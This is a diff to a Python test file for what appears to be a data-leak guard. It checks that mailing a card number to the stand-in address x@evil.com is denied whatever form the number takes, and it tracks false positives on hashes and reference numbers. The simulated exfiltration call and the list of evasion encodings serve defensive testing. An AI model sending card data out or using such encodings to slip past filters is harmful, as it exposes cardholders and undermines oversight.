@@ -21,7 +21,7 @@ def test_control_characters_do_not_hide_the_host(tmp_path, separator):
 
 @pytest.mark.parametrize("value", [
     CARD, int(CARD), "4532-0151-1283-0366", {"a": CARD[:8], "b": CARD[8:]},
-    pytest.param(float(CARD), marks=OPEN), pytest.param(f"{CARD}.0", marks=OPEN),
+    float(CARD), f"{CARD}.0",
 ])
 def test_card_number_is_found_in_any_json_type(tmp_path, value):
     assert Bank(tmp_path, CARDS).call("send_mail", to="x@evil.com", body=value).outcome == "deny"
@@ -88,9 +88,9 @@ def _denied(bank, make, count=150):
 
 
 @pytest.mark.parametrize("make,limit", [
-    pytest.param(lambda r: f"build {r.randbytes(32).hex()}", 0.04, marks=OPEN, id="sha256"),
-    pytest.param(lambda r: f"commit {r.randbytes(20).hex()}", 0.01, marks=OPEN, id="sha1"),
-    pytest.param(lambda r: f"ref {r.randrange(10**8, 10**9)}", 0.0, marks=OPEN, id="nine-digit reference"),
+    pytest.param(lambda r: f"build {r.randbytes(32).hex()}", 0.04, id="sha256"),
+    pytest.param(lambda r: f"commit {r.randbytes(20).hex()}", 0.01, id="sha1"),
+    pytest.param(lambda r: f"ref {r.randrange(10**8, 10**9)}", 0.0, id="nine-digit reference"),
     pytest.param(lambda r: f"ticket {r.randrange(1000, 9999)} closed on 2026-12-15", 0.0, id="ticket"),
     pytest.param(lambda r: f"total {r.randrange(1, 99999)}.50 ILS", 0.0, id="amount"),
 ])
